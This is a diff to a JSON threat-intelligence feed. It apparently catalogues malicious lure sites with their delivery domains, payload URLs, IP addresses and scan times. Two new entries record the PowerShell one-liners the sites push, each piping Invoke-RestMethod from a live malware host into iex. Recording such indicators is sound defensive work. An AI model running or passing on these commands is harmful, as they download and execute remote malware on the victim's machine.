@@ -1,5 +1,48 @@
 [
   {
+    "UrlDomain": "acs2026p3.infinityfree.me",
+    "DeliveryUrl": [
+      "cosmical2049.com"
+    ],
+    "PayloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "IP": [
+      "185.27.134.226"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
+    "ResolvedDownloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "ReportId": "cmxgf31hl03wm0omlafxhmhcg",
+    "ScannedAt": "2026-12-09T17:43:41.938000+00:00"
+  },
+  {
+    "UrlDomain": "plexique.de",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5"
+    ],
+    "IP": [
+      "85.13.137.71"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex"
+    ],
+    "ReportId": "cmxgf1hlc03ve0omlfh64hibr",
+    "ScannedAt": "2026-12-09T17:42:29.523000+00:00"
+  },
+  {
     "UrlDomain": "rutstudio.pl",
     "DeliveryUrl": [
       "ter.megerebete.click",
